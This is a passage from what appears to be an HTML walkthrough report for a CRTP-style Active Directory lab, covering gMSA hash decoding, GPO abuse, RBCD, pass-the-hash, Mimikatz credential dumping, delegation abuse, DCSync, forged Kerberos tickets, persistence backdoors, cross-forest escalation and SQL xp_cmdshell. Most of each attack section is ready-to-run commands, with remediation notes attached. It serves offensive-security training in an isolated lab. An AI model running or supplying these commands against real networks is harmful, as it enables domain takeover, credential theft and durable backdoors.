+# 2b) No DSInternals + no CNG MD4 (Server 2022)? Self-contained MD4 decoder:
+Add-Type -TypeDefinition @"
+using System;
+public static class Md4 {
+  static uint ROL(uint v,int s){return (v&lt;&lt;s)|(v&gt;&gt;(32-s));}
+  static uint F(uint x,uint y,uint z){return (x&amp;y)|(~x&amp;z);}
+  static uint G(uint x,uint y,uint z){return (x&amp;y)|(x&amp;z)|(y&amp;z);}
+  static uint H(uint x,uint y,uint z){return x^y^z;}
+  public static byte[] Hash(byte[] input){
+    uint A=0x67452301,B=0xefcdab89,C=0x98badcfe,D=0x10325476;
+    int o=input.Length; int pad=((56-(o+1)%64+64)%64)+1;
+    byte[] m=new byte[o+pad+8]; Array.Copy(input,m,o); m[o]=0x80;
+    ulong bl=(ulong)o*8; for(int i=0;i&lt;8;i++) m[m.Length-8+i]=(byte)(bl&gt;&gt;(8*i));
+    for(int off=0;off&lt;m.Length;off+=64){
+      uint[] X=new uint[16]; for(int i=0;i&lt;16;i++) X[i]=BitConverter.ToUInt32(m,off+i*4);
+      uint a=A,b=B,c=C,d=D;
+      int[] k1={0,1,2,3,4,5,6,7,8,9,10,11,12,13,14,15}; int[] s1={3,7,11,19};
+      for(int i=0;i&lt;16;i+=4){a=ROL(a+F(b,c,d)+X[k1[i]],s1[0]);d=ROL(d+F(a,b,c)+X[k1[i+1]],s1[1]);c=ROL(c+F(d,a,b)+X[k1[i+2]],s1[2]);b=ROL(b+F(c,d,a)+X[k1[i+3]],s1[3]);}
+      int[] k2={0,4,8,12,1,5,9,13,2,6,10,14,3,7,11,15}; int[] s2={3,5,9,13};
+      for(int i=0;i&lt;16;i+=4){a=ROL(a+G(b,c,d)+X[k2[i]]+0x5A827999U,s2[0]);d=ROL(d+G(a,b,c)+X[k2[i+1]]+0x5A827999U,s2[1]);c=ROL(c+G(d,a,b)+X[k2[i+2]]+0x5A827999U,s2[2]);b=ROL(b+G(c,d,a)+X[k2[i+3]]+0x5A827999U,s2[3]);}
+      int[] k3={0,8,4,12,2,10,6,14,1,9,5,13,3,11,7,15}; int[] s3={3,9,11,15};
+      for(int i=0;i&lt;16;i+=4){a=ROL(a+H(b,c,d)+X[k3[i]]+0x6ED9EBA1U,s3[0]);d=ROL(d+H(a,b,c)+X[k3[i+1]]+0x6ED9EBA1U,s3[1]);c=ROL(c+H(d,a,b)+X[k3[i+2]]+0x6ED9EBA1U,s3[2]);b=ROL(b+H(c,d,a)+X[k3[i+3]]+0x6ED9EBA1U,s3[3]);}
+      A+=a;B+=b;C+=c;D+=d;
+    }
+    byte[] r=new byte[16];
+    Array.Copy(BitConverter.GetBytes(A),0,r,0,4); Array.Copy(BitConverter.GetBytes(B),0,r,4,4);
+    Array.Copy(BitConverter.GetBytes(C),0,r,8,4); Array.Copy(BitConverter.GetBytes(D),0,r,12,4);
+    return r;
+  }
+}
+"@
+$cpo = [BitConverter]::ToUInt16($blob,8)          # CurrentPassword offset (=16)
+$cur = New-Object byte[] 256
+[Array]::Copy($blob,$cpo,$cur,0,256)
+$ntlm = ([Md4]::Hash($cur) | % { $_.ToString('x2') }) -join ''
+"gmsa-web`$ NTLM = $ntlm"
+# verified result (rotates every 30 days): 7dae25296f4b6af43658a7a1cddbc140</code></pre>
+  <p class="cmd-note"><b>Why:</b> the blob's <i>CurrentPassword</i> field (256 bytes at offset 16) is the account secret; its NT hash is <code>MD4(password)</code>. Sanity-check the decoder with <code>MD4("") = 31d6cfe0d16ae931b73c59d7e0c089c0</code>.</p>
+<pre><code># 3) Pass-the-Hash as the DA gMSA and inject a TGT  (run INTERACTIVELY - RDP/console)
+.\Rubeus.exe asktgt /user:gmsa-web$ /rc4:&lt;nthash&gt; /domain:dollarcorp.moneycorp.local /dc:dc-child.dollarcorp.moneycorp.local /ptt
+
+# 4) Confirm Domain Admin
+dir \\dc-child.dollarcorp.moneycorp.local\C$
+
+# Kali alternative (reads + decodes in one step; avoids all of the above):
+nxc ldap dc-child.dollarcorp.moneycorp.local -u studentuser -p 'Passw0rd@123' --gmsa
+python3 gMSADumper.py -u studentuser -p 'Passw0rd@123' -d dollarcorp.moneycorp.local</code></pre>
+  <p class="cmd-note"><b>Why:</b> <code>asktgt /ptt</code> injects a Domain Admin ticket for <code>gmsa-web$</code>. Run it in an <b>interactive</b> session &mdash; over WinRM, <code>/ptt</code> fails with <i>Error 1312 (no logon session)</i> even though the TGT request itself succeeds.</p>
+  <div class="ii"><b>Impact</b> Immediate Domain Admin on dollarcorp.</div>
+  <div class="rr"><b>Remediation</b> Never place service accounts in DA; tightly scope <code>PrincipalsAllowedToRetrieveManagedPassword</code>.</div>
+</div>
+
+<!-- ============ 8. GPO ============ -->
+<div class="finding high" id="f8">
+  <div class="fhead"><span class="fid">08</span><h2>GPO abuse — Lab-Workstation-Policy</h2><span class="sev high">High</span></div>
+  <p class="meta">Phase 3 · Target: GPO linked to the Workstations OU (WS-01)</p>
+  <h3>What it is</h3>
+  <p><code>studentuser</code> has edit rights over the GPO <code>Lab-Workstation-Policy</code>, which is linked to the OU containing WS-01. Editing the GPO pushes code / local-admin membership to every computer in scope.</p>
+  <h3 class="enum">Enumeration</h3>
+<pre><code>Get-DomainGPO | Get-DomainObjectAcl -ResolveGUIDs |
+  ? { $_.ActiveDirectoryRights -match 'Write' -and $_.SecurityIdentifier -eq (Get-DomainUser studentuser).objectsid }
+
+# Resolve the editable GPO's GUID (from ObjectDN above) to its friendly name:
+Get-DomainGPO -Identity '{5974DFE7-21FD-4FC1-9542-776953A76C5C}' | select displayname, gpcfilesyspath
+# -> displayname = Lab-Workstation-Policy
+
+# Better - enumerate GPO -> OU relationships directly
+Get-DomainOU | select name, gplink
+
+# Confirm WS-01 sits in the Workstations OU (closes the loop)
+Get-DomainComputer WS-01 | select name, distinguishedname
+
+# Who can edit GPOs (the usual attack goal)
+Get-DomainGPO | Get-DomainObjectAcl -ResolveGUIDs |
+  ? { $_.ActiveDirectoryRights -match 'WriteProperty|GenericAll|GenericWrite|WriteDacl' }</code></pre>
+  <p class="cmd-note"><b>Why:</b> confirms write/edit rights for studentuser on the GPO and that it applies to the Workstations OU.</p>
+  <h3 class="exp">Exploitation</h3>
+<pre><code>.\SharpGPOAbuse.exe --AddLocalAdmin --UserAccount studentuser --GPOName "Lab-Workstation-Policy"
+# on the target (or wait for refresh):
+gpupdate /force</code></pre>
+  <p class="cmd-note"><b>Why:</b> <code>--AddLocalAdmin</code> writes a Restricted-Groups/Task entry into the GPO making studentuser a local administrator on every machine the GPO targets (WS-01).</p>
+  <div class="ii"><b>Impact</b> Local admin / code execution on all computers in the OU.</div>
+  <div class="rr"><b>Remediation</b> Restrict GPO-edit delegation to tier-0; monitor GPO version/file changes.</div>
+</div>
+
+<!-- ============ 9. RBCD ============ -->
+<div class="finding high" id="f9">
+  <div class="fhead"><span class="fid">09</span><h2>Resource-based constrained delegation (RBCD)</h2><span class="sev high">High</span></div>
+  <p class="meta">Phase 3 · studentuser has GenericWrite over WS-01</p>
+  <h3>What it is</h3>
+  <p>With <code>GenericWrite</code> on the WS-01 computer object you can set <code>msDS-AllowedToActOnBehalfOfOtherIdentity</code> to an account you control, then use S4U to impersonate any user (e.g. Administrator) to WS-01.</p>
+  <h3 class="enum">Enumeration</h3>
+<pre><code>Get-DomainComputer WS-01 | select name,msds-allowedtoactonbehalfofotheridentity
+Get-DomainObjectAcl -Identity WS-01 -ResolveGUIDs | ? {$_.SecurityIdentifier -eq (Get-DomainUser studentuser).objectsid}</code></pre>
+  <p class="cmd-note"><b>Why:</b> confirms the attribute is empty (yours to set) and that studentuser can write to WS-01.</p>
+  <h3 class="exp">Exploitation</h3>
+<pre><code># 1) Create a computer account you control (Powermad):
+New-MachineAccount -MachineAccount fakepc -Password (ConvertTo-SecureString 'Fake123!' -AsPlainText -Force)
+# 2) Point WS-01's RBCD at it:
+Set-DomainRBCD -Identity WS-01 -DelegateFrom fakepc$
+# 3) S4U - get a ticket to WS-01 as Administrator:
+.\Rubeus.exe hash /password:Fake123! /user:fakepc$ /domain:dollarcorp.moneycorp.local
+.\Rubeus.exe s4u /user:fakepc$ /rc4:&lt;hash&gt; /impersonateuser:Administrator /msdsspn:cifs/ws-01 /ptt
+ls \\ws-01\c$</code></pre>
+  <p class="cmd-note"><b>Why:</b> steps 1–2 make WS-01 trust <code>fakepc$</code> to act for others; step 3's S4U2Self+S4U2Proxy yields a CIFS ticket to WS-01 as Administrator → SYSTEM-level file access.</p>
+  <p>Kali equivalent: <code>impacket-addcomputer</code> → <code>impacket-rbcd -action write</code> → <code>impacket-getST -impersonate Administrator</code>.</p>
+  <div class="ii"><b>Impact</b> SYSTEM on WS-01 via impersonation.</div>
+  <div class="rr"><b>Remediation</b> Remove write rights on computer objects; monitor the RBCD attribute.</div>
+</div>
+
+<!-- ============ 10. LATERAL ============ -->
+<div class="finding high" id="f10">
+  <div class="fhead"><span class="fid">10</span><h2>Lateral movement</h2><span class="sev high">High</span></div>
+  <p class="meta">Phase 4 · Move from WS-01 to SRV-01</p>
+  <h3>What it is</h3>
+  <p>Reuse recovered passwords/hashes/tickets to execute on other hosts — Pass-the-Hash, Over-Pass-the-Hash, Pass-the-Ticket.</p>
+  <h3 class="enum">Enumeration</h3>
+<pre><code>Find-LocalAdminAccess                 # where am I already admin
+Get-NetSession -ComputerName srv-01   # who is connected to SRV-01</code></pre>
+  <h3 class="exp">Exploitation</h3>
+<pre><code># Over-Pass-the-Hash (hash -> TGT -> use it):
+.\Rubeus.exe asktgt /user:svc-web /rc4:&lt;hash&gt; /ptt ; Enter-PSSession srv-01
+# Pass-the-Hash from Kali:
+impacket-wmiexec -hashes :&lt;nthash&gt; dollarcorp/svc-web@192.168.56.21
+evil-winrm -i 192.168.56.21 -u svc-web -H &lt;nthash&gt;
+netexec smb 192.168.56.0/24 -u svc-web -H &lt;nthash&gt;</code></pre>
+  <p class="cmd-note"><b>Why:</b> OverPtH converts an NTLM hash into a usable Kerberos TGT so you authenticate without the cleartext; <code>wmiexec</code>/<code>evil-winrm</code>/<code>netexec</code> execute remotely with just the hash.</p>
+  <div class="ii"><b>Impact</b> Code execution on other hosts; reach the box holding the DA session.</div>
+  <div class="rr"><b>Remediation</b> LAPS (unique local passwords), Credential Guard, deny workstation-to-workstation SMB/WinRM.</div>
+</div>
+
+<!-- ============ 11. CRED THEFT ============ -->
+<div class="finding crit" id="f11">
+  <div class="fhead"><span class="fid">11</span><h2>Credential theft — steal the DA session on SRV-01</h2><span class="sev crit">Critical</span></div>
+  <p class="meta">Phase 4 · srvadmin (Domain Admin) has a live session on SRV-01</p>
+  <h3>What it is</h3>
+  <p>SRV-01 runs a logon session as <code>srvadmin</code>, a Domain Admin. Once you are local admin on SRV-01, dump LSASS to recover its credentials.</p>
+  <h3 class="enum">Enumeration</h3>
+<pre><code>Find-DomainUserLocation -UserGroupIdentity 'Domain Admins'   # srvadmin on SRV-01</code></pre>
+  <h3 class="exp">Exploitation</h3>
+<pre><code># As local admin on SRV-01:
+.\SafetyKatz.exe "sekurlsa::logonpasswords" "exit"
+# or:
+Invoke-Mimikatz -Command '"sekurlsa::logonpasswords"'</code></pre>
+  <p class="cmd-note"><b>Why:</b> <code>sekurlsa::logonpasswords</code> reads credential material (NTLM hash / sometimes cleartext) of all logged-on users from LSASS — including <code>srvadmin</code>.</p>
+  <div class="ii"><b>Impact</b> Domain Admin credentials → DCSync / full domain.</div>
+  <div class="rr"><b>Remediation</b> Credential Guard, LSA protection (RunAsPPL), no interactive DA logons on member servers.</div>
+</div>
+
+<!-- ============ 12. UNCONSTRAINED ============ -->
+<div class="finding crit" id="f12">
+  <div class="fhead"><span class="fid">12</span><h2>Unconstrained delegation + printer bug</h2><span class="sev crit">Critical</span></div>
+  <p class="meta">Phase 5 · SRV-01 has unconstrained delegation</p>
+  <h3>What it is</h3>
+  <p>A host with unconstrained delegation caches the TGT of anyone who authenticates to it. Coerce the DC to authenticate to SRV-01 (MS-RPRN "printer bug"), capture <code>DC-CHILD$</code>'s TGT, then act as the DC.</p>
+  <h3 class="enum">Enumeration</h3>
+<pre><code>Get-DomainComputer -Unconstrained | select dnshostname    # SRV-01</code></pre>
+  <h3 class="exp">Exploitation</h3>
+<pre><code># On SRV-01 (local admin) - watch for incoming TGTs:
+.\Rubeus.exe monitor /interval:5 /nowrap
+# Coerce DC-CHILD to authenticate to SRV-01:
+.\SpoolSample.exe DC-CHILD SRV-01
+# Rubeus captures DC-CHILD$ TGT -> inject it:
+.\Rubeus.exe ptt /ticket:&lt;base64&gt;
+# Now act as the DC (DCSync - see §14).</code></pre>
+  <p class="cmd-note"><b>Why:</b> <code>monitor</code> harvests tickets that land on SRV-01; <code>SpoolSample</code> forces DC-CHILD's computer account to connect (printer RPC), leaving its TGT on SRV-01; injecting it lets you impersonate the DC. Kali: <code>printerbug.py</code> / PetitPotam.</p>
+  <div class="ii"><b>Impact</b> Domain controller identity → full domain compromise.</div>
+  <div class="rr"><b>Remediation</b> Avoid unconstrained delegation; mark DAs "sensitive, cannot be delegated"; disable Print Spooler on DCs.</div>
+</div>
+
+<!-- ============ 13. CONSTRAINED ============ -->
+<div class="finding high" id="f13">
+  <div class="fhead"><span class="fid">13</span><h2>Constrained delegation (S4U) — svc-sql</h2><span class="sev high">High</span></div>
+  <p class="meta">Phase 5 · svc-sql → CIFS/DC-CHILD (protocol transition)</p>
+  <h3>What it is</h3>
+  <p>Having compromised <code>svc-sql</code> (via Kerberoast), you can abuse its constrained delegation to <code>CIFS/DC-CHILD</code> with protocol transition to obtain a ticket to the DC as any user.</p>
+  <h3 class="enum">Enumeration</h3>
+<pre><code>Get-DomainUser -TrustedToAuth | select samaccountname,msds-allowedtodelegateto</code></pre>
+  <h3 class="exp">Exploitation</h3>
+<pre><code>.\Rubeus.exe hash /password:Autumn2026 /user:svc-sql /domain:dollarcorp.moneycorp.local
+.\Rubeus.exe s4u /user:svc-sql /rc4:&lt;hash&gt; /impersonateuser:Administrator \
+   /msdsspn:CIFS/dc-child.dollarcorp.moneycorp.local /altservice:HOST,LDAP /ptt
+ls \\dc-child.dollarcorp.moneycorp.local\c$</code></pre>
+  <p class="cmd-note"><b>Why:</b> S4U2Self gets a ticket to svc-sql <i>as Administrator</i>, S4U2Proxy forwards it to the allowed SPN; <code>/altservice</code> lets you request other services (HOST/LDAP → enables DCSync) from the same ticket. Kali: <code>impacket-getST -spn CIFS/dc-child... -impersonate Administrator</code>.</p>
+  <div class="ii"><b>Impact</b> Administrator access to the DC (file system, and via LDAP → DCSync).</div>
+  <div class="rr"><b>Remediation</b> Prefer RBCD; mark sensitive accounts non-delegatable; avoid protocol transition.</div>
+</div>
+
+<!-- ============ 14. DCSYNC ============ -->
+<div class="finding crit" id="f14">
+  <div class="fhead"><span class="fid">14</span><h2>DCSync</h2><span class="sev crit">Critical</span></div>
+  <p class="meta">Phase 6 · appadmin holds replication rights</p>
+  <h3>What it is</h3>
+  <p>Accounts with <i>Replicating Directory Changes (All)</i> can ask a DC to replicate secrets — including the <code>krbtgt</code> hash that enables Golden Tickets. You reached <code>appadmin</code> via §5.</p>
+  <h3 class="enum">Enumeration</h3>
+<pre><code>Get-DomainObjectAcl -Identity "dc=dollarcorp,dc=moneycorp,dc=local" -ResolveGUIDs |
+  ? {$_.ObjectAceType -match 'Replication-Get'} | select SecurityIdentifier,ObjectAceType</code></pre>
+  <h3 class="exp">Exploitation</h3>
+<pre><code># As appadmin:
+Invoke-Mimikatz -Command '"lsadump::dcsync /user:dollarcorp\krbtgt"'
+Invoke-Mimikatz -Command '"lsadump::dcsync /user:dollarcorp\Administrator"'
+# Kali alternative:
+impacket-secretsdump dollarcorp/appadmin:'Newp@ss123!'@192.168.56.5 -just-dc</code></pre>
+  <p class="cmd-note"><b>Why:</b> <code>dcsync</code> impersonates a DC's replication request to pull a target account's hashes without touching LSASS on the DC. Save the <code>krbtgt</code> hash and domain SID.</p>
+  <div class="ii"><b>Impact</b> All domain hashes → Golden Ticket → permanent domain dominance.</div>
+  <div class="rr"><b>Remediation</b> Restrict replication rights to DCs only; alert on <code>DsGetNCChanges</code> from non-DC principals.</div>
+</div>
+
+<!-- ============ 15. TICKETS ============ -->
+<div class="finding crit" id="f15">
+  <div class="fhead"><span class="fid">15</span><h2>Golden / Silver / Diamond tickets</h2><span class="sev crit">Critical</span></div>
+  <p class="meta">Phase 7 · forged Kerberos tickets</p>
+  <h3>What it is</h3>
+  <p>With the <code>krbtgt</code> hash (Golden) or a service/computer hash (Silver) you forge Kerberos tickets for any identity. Diamond is a stealthier Golden variant that modifies a real TGT.</p>
+  <h3 class="exp">Golden ticket</h3>
+<pre><code>Invoke-Mimikatz -Command '"kerberos::golden /user:Administrator /domain:dollarcorp.moneycorp.local /sid:&lt;domainSID&gt; /krbtgt:&lt;hash&gt; /ptt"'
+# Kali: impacket-ticketer -nthash &lt;krbtgt&gt; -domain-sid &lt;sid&gt; -domain dollarcorp.moneycorp.local Administrator</code></pre>
+  <p class="cmd-note"><b>Why:</b> forges a TGT as Administrator signed by krbtgt — valid for any service, survives everyone's password reset except krbtgt.</p>
+  <h3 class="exp">Silver ticket</h3>
+<pre><code>Invoke-Mimikatz -Command '"kerberos::golden /domain:dollarcorp.moneycorp.local /sid:&lt;sid&gt; /target:srv-01.dollarcorp.moneycorp.local /service:cifs /rc4:&lt;srv-01$ hash&gt; /user:Administrator /ptt"'</code></pre>
+  <p class="cmd-note"><b>Why:</b> forges a TGS for one service using that service/computer hash — never contacts the DC, so it's quiet.</p>
+  <h3 class="exp">Diamond ticket</h3>
+<pre><code>.\Rubeus.exe diamond /krbkey:&lt;krbtgt AES key&gt; /user:studentuser /password:Passw0rd@123 /enctype:aes /ticketuser:Administrator /domain:dollarcorp.moneycorp.local /dc:dc-child.dollarcorp.moneycorp.local /ptt</code></pre>
+  <div class="ii"><b>Impact</b> Arbitrary identity, long-lived, DA-equivalent access.</div>
+  <div class="rr"><b>Remediation</b> Reset <code>krbtgt</code> twice; rotate service/computer passwords; behavioural ticket detection.</div>
+</div>
+
+<!-- ============ 16. PERSISTENCE ============ -->
+<div class="finding high" id="f16">
+  <div class="fhead"><span class="fid">16</span><h2>Domain persistence</h2><span class="sev high">High</span></div>
+  <p class="meta">Phase 7 · durable backdoors (with DA)</p>
+  <h3 class="exp">Techniques &amp; commands</h3>
+<pre><code># Skeleton Key (master password in LSASS on the DC):
+Invoke-Mimikatz -Command '"misc::skeleton"' -ComputerName dc-child
+# DSRM (dump + enable the DSRM admin for network logon):
+Invoke-Mimikatz -Command '"lsadump::sam"' -ComputerName dc-child
+# Custom SSP (persistent credential logger):
+Invoke-Mimikatz -Command '"misc::memssp"'
+# AdminSDHolder (rights re-applied to protected groups hourly):
+Add-DomainObjectAcl -TargetIdentity 'CN=AdminSDHolder,CN=System,DC=dollarcorp,DC=moneycorp,DC=local' -PrincipalIdentity studentuser -Rights All
+# ACL persistence (grant yourself DCSync):
+Add-DomainObjectAcl -TargetIdentity 'DC=dollarcorp,DC=moneycorp,DC=local' -PrincipalIdentity studentuser -Rights DCSync</code></pre>
+  <p class="cmd-note"><b>Why each:</b> Skeleton Key lets any account log in with a master password; DSRM gives a local-DC backdoor; memssp logs credentials; AdminSDHolder re-grants your rights every hour even if removed; the DCSync ACE lets a normal user pull hashes forever.</p>
+  <div class="rr"><b>Remediation</b> Monitor DC LSASS tampering, DSRM logon behaviour, SSP registration, and AdminSDHolder/domain-root ACL changes.</div>
+</div>
+
+<!-- ============ 17. CROSS-DOMAIN ============ -->
+<div class="finding crit" id="f17">
+  <div class="fhead"><span class="fid">17</span><h2>Cross-domain — child → parent (SID history)</h2><span class="sev crit">Critical</span></div>
+  <p class="meta">Phase 8 · dollarcorp DA → Enterprise Admin on moneycorp</p>
+  <h3>What it is</h3>
+  <p>Inside one forest, SID filtering is not applied between parent and child. Forge a Golden Ticket in dollarcorp and inject the <b>Enterprise Admins</b> SID (<code>&lt;rootSID&gt;-519</code>) into SID history — the root DC honours it.</p>
+  <h3 class="enum">Enumeration</h3>
+<pre><code>Get-DomainSID                                   # child SID
+Get-DomainSID -Domain moneycorp.local           # root SID (for -519)
+Get-DomainTrust                                  # confirm ParentChild</code></pre>
+  <h3 class="exp">Exploitation</h3>
+<pre><code>Invoke-Mimikatz -Command '"kerberos::golden /user:Administrator /domain:dollarcorp.moneycorp.local /sid:&lt;childSID&gt; /krbtgt:&lt;child krbtgt hash&gt; /sids:&lt;rootSID&gt;-519 /ptt"'
+ls \\dc-root.moneycorp.local\c$
+Invoke-Mimikatz -Command '"lsadump::dcsync /domain:moneycorp.local /user:moneycorp\Administrator"'</code></pre>
+  <p class="cmd-note"><b>Why:</b> <code>/sids:&lt;rootSID&gt;-519</code> adds Enterprise Admins to the forged ticket's SID history; because intra-forest trust doesn't filter it, you gain EA over the whole forest. Kali: <code>impacket-ticketer ... -extra-sid &lt;rootSID&gt;-519</code>.</p>
+  <div class="ii"><b>Impact</b> Enterprise Admin across the entire forest.</div>
+  <div class="rr"><b>Remediation</b> Treat the forest as one security boundary; protect every domain's krbtgt; enable SID filtering where supported.</div>
+</div>
+
+<!-- ============ 18. CROSS-FOREST ============ -->
+<div class="finding high" id="f18">
+  <div class="fhead"><span class="fid">18</span><h2>Cross-forest — moneycorp → eurocorp</h2><span class="sev high">High</span></div>
+  <p class="meta">Phase 9 · two-way forest trust; svc-euro, EuroResources, cross-forest ACL</p>
+  <h3>What it is</h3>
+  <p>A forest trust links moneycorp and eurocorp. SID filtering applies across forests (so arbitrary SID-history injection is blocked), but you can still abuse the trust key, Kerberoast across it, and use seeded foreign access.</p>
+  <h3 class="exp">a) Forest trust-key abuse</h3>
+<pre><code># On DC-ROOT (as EA):
+Invoke-Mimikatz -Command '"lsadump::trust /patch"'
+Invoke-Mimikatz -Command '"kerberos::golden /user:Administrator /domain:moneycorp.local /sid:&lt;rootSID&gt; /rc4:&lt;forest trust key&gt; /service:krbtgt /target:eurocorp.local /ticket:ff.kirbi"'
+.\Rubeus.exe asktgs /ticket:ff.kirbi /service:CIFS/dc-forest.eurocorp.local /ptt</code></pre>
+  <p class="cmd-note"><b>Why:</b> the inter-forest trust key lets you forge an inter-realm TGT and request tickets for eurocorp services the trust permits.</p>
+  <h3 class="exp">b) Cross-forest Kerberoast (svc-euro)</h3>
+<pre><code>.\Rubeus.exe kerberoast /domain:eurocorp.local /user:svc-euro /nowrap
+# Kali: impacket-GetUserSPNs eurocorp.local/studentuser:'Passw0rd@123' -target-domain eurocorp.local -dc-ip 192.168.56.7 -request</code></pre>
+  <h3 class="exp">c) Foreign principal &amp; cross-forest ACL</h3>
+<pre><code>Get-DomainForeignGroupMember -Domain eurocorp.local    # studentuser in EuroResources
+# studentuser has GenericAll over eurocorp\svc-euro:
+Set-DomainUserPassword -Identity svc-euro -AccountPassword (ConvertTo-SecureString 'Euro123!' -AsPlainText -Force) -Domain eurocorp.local</code></pre>
+  <p class="cmd-note"><b>Why:</b> the dollarcorp user was placed in a eurocorp group and granted an ACL over a eurocorp account — inherited access across the trust.</p>
+  <div class="ii"><b>Impact</b> Authenticated access into the trusting forest; control of eurocorp accounts.</div>
+  <div class="rr"><b>Remediation</b> Selective authentication on trusts; audit foreign security principals and cross-forest ACLs; strong SPN passwords in every forest.</div>
+</div>
+
+<!-- ============ 19. SQL ============ -->
+<div class="finding high" id="f19">
+  <div class="fhead"><span class="fid">19</span><h2>SQL Server trust abuse</h2><span class="sev high">High</span></div>
+  <p class="meta">Phase 10 · SRV-01\SQLEXPRESS (xp_cmdshell + links)</p>
+  <h3>What it is</h3>
+  <p>SRV-01 runs SQL with <code>xp_cmdshell</code> enabled, giving OS command execution, and linked servers allow query execution across instances.</p>
+  <h3 class="enum">Enumeration</h3>
+<pre><code>Import-Module .\PowerUpSQL.ps1
+Get-SQLInstanceDomain | Get-SQLServerInfo        # find SQL via SPNs
+Invoke-SQLAudit -Instance srv-01\SQLEXPRESS      # misconfigs
+Get-SQLServerLinkCrawl -Instance srv-01\SQLEXPRESS   # follow DB links</code></pre>
+  <h3 class="exp">Exploitation</h3>
+<pre><code># OS command via xp_cmdshell:
+Invoke-SQLOSCmd -Instance srv-01\SQLEXPRESS -Command "whoami" -RawResults
+# Kali:
+impacket-mssqlclient dollarcorp/studentuser:'Passw0rd@123'@192.168.56.21 -windows-auth
+SQL&gt; enable_xp_cmdshell
+SQL&gt; xp_cmdshell whoami
+# Execute across a linked server:
+Get-SQLServerLinkCrawl -Instance srv-01\SQLEXPRESS -Query "exec master..xp_cmdshell 'whoami'"</code></pre>
+  <p class="cmd-note"><b>Why:</b> <code>xp_cmdshell</code> runs OS commands as the SQL service account; <code>Get-SQLServerLinkCrawl</code> walks linked-server chains and runs your query at the far end (including cross-forest links).</p>
+  <div class="ii"><b>Impact</b> Code execution on the SQL host and across trusted DB links.</div>
+  <div class="rr"><b>Remediation</b> Disable <code>xp_cmdshell</code>; least-privilege SQL service accounts; remove unnecessary linked servers.</div>
+</div>
+
+<div class="note">All testing was performed in an isolated lab you own. Replace placeholders (<code>&lt;hash&gt;</code>, <code>&lt;domainSID&gt;</code>, <code>&lt;childSID&gt;</code>, <code>&lt;rootSID&gt;</code>) with values recovered in earlier steps. Run Windows PoCs from the WS-01 foothold and Impacket/netexec PoCs from Kali (192.168.56.10).</div>
+
+<footer>CRTP lab · detailed walkthrough report · authorized learning use only in an isolated environment</footer>
+</div>
+</body>
+</html>
